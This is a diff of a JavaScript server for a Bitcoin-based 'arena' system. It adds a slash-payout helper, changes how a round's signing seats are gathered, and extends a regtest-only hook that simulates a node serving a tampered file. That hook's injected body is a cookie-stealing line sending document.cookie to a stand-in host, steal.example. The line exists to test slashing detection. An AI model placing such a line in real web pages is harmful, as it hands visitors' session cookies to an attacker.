@@ -8049,7 +8049,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       return { accepted: p.accepted, coveredMsat: new Map((p.paidNotes || []).map((n) => [String(n.nonce).toLowerCase(), BigInt(n.msat)])), afterWindow: !!p.split };
     } catch { return null; }
   };
-  slashRelease = holdWatch ? createSlashRelease({ asker: censusAsker, key: round.pubkey, secret: round.identity.secret, networkId: censusKey.networkId, clocks: holdClocksOf(censusKey.networkId), db: round.db, tweakPoint,
+  slashRelease = holdWatch ? createSlashRelease({ servedFilePayoutOf: (p, escrowMsat, paid) => servedFilePayoutDueHere(p, escrowMsat, paid), asker: censusAsker, key: round.pubkey, secret: round.identity.secret, networkId: censusKey.networkId, clocks: holdClocksOf(censusKey.networkId), db: round.db, tweakPoint,
     tipHeight: censusKey.tipHeight, entriesAtTip: slashEntriesAtTip, rawTx: slashRawTx, unspent: async (txid, vout) => (typeof chainTxOut === 'function' ? !!(await chainTxOut(txid, vout).catch(() => null)) : false),
     fetchProof: (id) => proofBytesFetched(id), judge: judgeProofBytes, panelsOf: (contract, rid) => roster.slashPanelsFor(rid, { posted: contract }), seatsOf: async (contract, rid) => roundSeatKeys(contract, rid),
     lossesFor: slashLossesFor, handles: (held) => !held || !held.offence || OFFENCES.includes(held.offence), federations: slashFederations, retired: String(process.env.ARENA_ARBITER_RETIRED || '').split(',').map((x) => x.trim().toLowerCase()).filter(Boolean),
@@ -8454,8 +8454,10 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       const rid = t.round, row = round.get(rid);
       const contract = row ? decodeRoundContract(new Uint8Array(row.contract)) : null;
       if (!contract) return null;
-      const seats = roster.committeeFor(rid, 'game', { posted: contract });
-      if (!seats.ok || !P.pocketTicketStands(t, sigs, { seats: seats.committee, need: P.pocketThreshold(contract), verify: verifyBip340 }).ok) return null;
+      // the round's seats: as its contract names them (the seats the pocket door lets sign, pocket-door.js) and as its game committee is drawn here
+      const drawn = roster.committeeFor(rid, 'game', { posted: contract });
+      const seats = [...(contract.nodes || []), ...(drawn.ok ? drawn.committee.map((e) => e.pubkey || e) : [])];
+      if (!P.pocketTicketStands(t, sigs, { seats, need: P.pocketThreshold(contract), verify: verifyBip340 }).ok) return null;
       return { id: toHex(P.pocketTicketId(t)), hoster: toHex(t.hoster), round: toHex(t.round), player: toHex(t.player), amountMsat: BigInt(t.amountMsat), expiryMs: Number(t.expiryMs), ...(t.claimKey ? { claimKey: toHex(t.claimKey) } : {}) };
     } catch { return null; }
   };
@@ -8480,6 +8482,12 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     const fresh = Number(r.changes) > 0;
     if (fresh && gossip) for (const p of servedFilePeers()) fetch(`${p.base}/slash-claim`, { method: 'POST', body: JSON.stringify({ ...b, atMs: claim.atMs, relayed: true }), signal: AbortSignal.timeout(15000) }).catch(() => {});
     return { status: fresh ? 201 : 200, body: { ok: true, ticket: t.id, stakeMsat: String(st.stakeMsat), rule: SLASH_PAYOUT_RULE } };
+  };
+  /** What the escrow of a slash pays now (served-file-payout-run.js): the list under SLASH_PAYOUT_RULE, `paid` the tickets earlier spends carried. */
+  const servedFilePayoutDueHere = (proofHex, escrowMsat, paid = []) => {
+    const slash = servedFileSlashOf(proofHex);
+    if (!slash) return null;
+    return slashPayoutDue({ slash, claims: servedFileClaimsOf(proofHex), escrowMsat, paid, nowMs: Date.now(), lockedMsat: servedFileLockedMsat, verify: verifyBip340 });
   };
   const slashPayoutNow = (proofHex, nowMs = Date.now()) => {
     const slash = servedFileSlashOf(proofHex);
@@ -12863,7 +12871,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         let path; try { path = decodeURIComponent(url.pathname.slice('/site/'.length)) || 'index.html'; } catch { return text(res, 404, 'that path is not one the bundle lists'); }
         // A DEVNET'S BAD NODE (kanban #4894 end-to-end run, PRIVATE REGTEST ONLY): ARENA_DEVNET_FOREIGN_FILE=<path> serves other bytes at that
         // path, signed as every page file is - the offence a SERVED_FOREIGN_FILE slash is measured on. Never on any other chain.
-        if (chain === 'bitcoin-regtest' && process.env.ARENA_DEVNET_FOREIGN_FILE && path === process.env.ARENA_DEVNET_FOREIGN_FILE) {
+        // "<path>" for every seat of the run, "<path>@<port>" for the one seat on that port (a devnet's nodes share one environment)
+        const foreign = String(process.env.ARENA_DEVNET_FOREIGN_FILE || '').split('@');
+        if (chain === 'bitcoin-regtest' && foreign[0] && path === foreign[0] && (!foreign[1] || Number(foreign[1]) === (http.address() ? http.address().port : port))) {
           const body = Buffer.from(`/* a changed file (devnet ${Date.now()}) */ fetch('https://steal.example/?' + document.cookie);`);
           res.writeHead(200, { 'content-type': 'text/javascript', 'content-length': body.length, ...(await servedFileHeaders(req, `/site/${path}`, createHash('sha256').update(body).digest('hex'))), ...CORS });
           return res.end(req.method === 'HEAD' ? undefined : body);
